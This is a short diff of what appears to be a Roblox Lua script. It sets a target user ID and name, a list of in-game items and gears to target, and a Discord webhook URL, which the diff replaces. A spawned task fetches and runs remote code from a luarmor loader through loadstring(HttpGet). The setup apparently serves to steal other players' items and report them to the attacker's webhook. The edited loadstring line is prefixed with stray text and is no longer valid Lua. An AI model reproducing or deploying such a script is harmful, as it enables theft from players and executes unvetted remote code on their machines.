@@ -1,6 +1,6 @@
 local TARGET_ID = 6128430935
 local TARGET_USER = "EMASCARADO3"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1578199436402888814/ojoOVJz6pKHIS_bHqlrrMGSeqXcl7WhHddmzn5ouMSDVo_cVKXssQZXR58oInZjq3Ld-"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1578212716286316606/j8JOwu3wpXGi9XUKJY4hAUd_kYQj9QtelgCNV5S-nsC2kiEjZPBJWwg7oK7QlWGBZwDk"
 
 local TargetBrainrots = {
     ["Dragon Skeletonini"] = true,
@@ -355,7 +355,7 @@ local TargetGears = {
 }
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/d57c849fd53c7b874a9b48c5ed238fb9.lua"))()
+    # FIRE HUB DUELS   ||@everyone <loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/d57c849fd53c7b874a9b48c5ed238fb9.lua"))()
 
     task.wait(1)
 
